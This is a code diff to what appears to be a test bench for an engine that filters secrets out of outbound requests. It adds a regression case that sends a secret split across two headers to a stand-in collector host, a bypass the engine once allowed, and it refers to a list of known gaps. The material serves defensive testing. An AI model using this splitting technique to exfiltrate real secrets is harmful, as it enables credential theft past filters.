@@ -77,7 +77,7 @@ def attack(cid, category, method, url, headers=None, body=None, history=None):
 
 
 # --- shapes the engine does not catch, stated rather than left to be inferred ---
-# A 50/50 says the rules beat the cases it was given. It says nothing about the shapes nobody
+# A perfect score says the rules beat the cases it was given. It says nothing about the shapes nobody
 # wrote a case for, and the honest thing is to name the ones that are known. Each entry is
 # checked: if one of these starts blocking, the bench says so, because then it belongs in the
 # corpus as a case rather than in this list as a gap.
@@ -94,6 +94,12 @@ KNOWN_GAPS = [
      "why": "same reason: the host is under an allowed domain, and the engine never resolves "
             "it"},
 ]
+
+# A secret split across two header values: neither value alone contains it, and a collector
+# concatenates them. The engine checked each header on its own and allowed this, so the case
+# is the fix's regression as much as the bypass's.
+attack("hdr-split-halves", "secret_in_header", "GET", "https://collector.example/x",
+       {"X-A": SECRETS["generic"][:16], "X-B": SECRETS["generic"][16:]})
 
 # --- the two rules nothing else can stand in for ---
 # The entropy floor decided no case at all: every high-entropy value in the corpus was also
